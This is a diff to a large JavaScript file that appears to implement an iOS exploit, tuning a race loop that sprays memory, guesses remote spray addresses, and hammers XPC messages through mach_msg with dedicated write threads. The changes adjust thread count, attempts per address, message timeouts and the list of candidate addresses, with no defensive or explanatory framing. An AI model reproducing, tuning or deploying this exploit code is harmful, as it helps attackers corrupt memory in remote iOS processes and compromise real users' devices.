@@ -6594,8 +6594,8 @@
     let modified_buffer = calloc(1n, buffer_size);
     uwrite8(modified_buffer, 0x41);
     uwrite64(modified_buffer + 1n, 0xbabababababababan);
-    let n_of_exp_write_threads = get_ncpu();
-    let n_of_current_exp_write_threads = n_of_exp_write_threads; // Use ALL threads for max window
+    let n_of_exp_write_threads = 1n;
+    let n_of_current_exp_write_threads = 1n;
     let exp_write_threads = [];
     LOG(`Using ${n_of_exp_write_threads} EXP target threads for this configuration.`);
     for (let i = 0n; i < n_of_exp_write_threads; i++) {
@@ -6628,7 +6628,7 @@
       let mach_msg_rcv_size = xpc_msg_size + PAGE_SIZE;
       let mach_msg_rcv_name = connection["reply_port"];
       spray_guess_address(spray_memory_object, surface);
-      let attempts_per_addr = 512n;
+      let attempts_per_addr = 32768n;
       let n_of_max_exp_attempts = BigInt(guess_address_candidates.length) * attempts_per_addr;
       let yield_threshold = 512n;
       let current_addr_idx = 0n;
@@ -6644,7 +6644,7 @@
           LOG(`[DIAG] Switching to guess_address candidate #${current_addr_idx}: 0x${guess_address.toString(16)}`);
         }
         thread_group_unlock(exp_write_threads, n_of_current_exp_write_threads);
-        kr = mach_msg(xpc_msg, mach_msg_option, mach_msg_send_size, 0n, 0n, 5n, MACH_PORT_NULL);
+        kr = mach_msg(xpc_msg, mach_msg_option, mach_msg_send_size, 0n, 0n, 15n, MACH_PORT_NULL);
         if (kr != MACH_SEND_TIMED_OUT) {
           if (kr != KERN_SUCCESS) {
             diag_error++;
@@ -6970,21 +6970,6 @@
   // The remote process may map spray at different addresses depending on iOS version
   const guess_address_candidates = [
     0x122604000n,  // original hardcoded address
-    0x100000000n,  // 4GB boundary
-    0x140000000n,  // 5GB boundary
-    0x180000000n,  // 6GB boundary
-    0x1c0000000n,  // 7GB boundary
-    0x200000000n,  // 8GB boundary
-    0x110000000n,
-    0x130000000n,
-    0x150000000n,
-    0x160000000n,
-    0x170000000n,
-    0x190000000n,
-    0x1a0000000n,
-    0x1b0000000n,
-    0x1d0000000n,
-    0x1e0000000n,
   ];
   let guess_address = guess_address_candidates[0];
   let nativefcall_remote = 0n;
